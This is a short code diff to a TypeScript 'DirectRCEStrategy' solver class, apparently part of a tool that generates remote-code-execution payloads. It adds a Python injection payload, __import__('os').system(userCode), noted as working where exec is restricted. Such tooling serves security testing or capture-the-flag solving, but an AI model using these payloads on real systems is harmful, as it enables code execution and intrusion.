@@ -78,6 +78,13 @@ export class DirectRCEStrategy implements SolverStrategy {
         payload: `exec(${JSON.stringify(code)})`,
         technique: 'Direct RCE: exec(userCode)',
       }));
+
+      // __import__('os').system() — import + execute in one step,
+      // works even when exec is restricted
+      results.push(chainToResult({
+        payload: `__import__('os').system(${JSON.stringify(code)})`,
+        technique: 'Direct RCE: __import__("os").system(userCode)',
+      }));
     }
 
     return results;
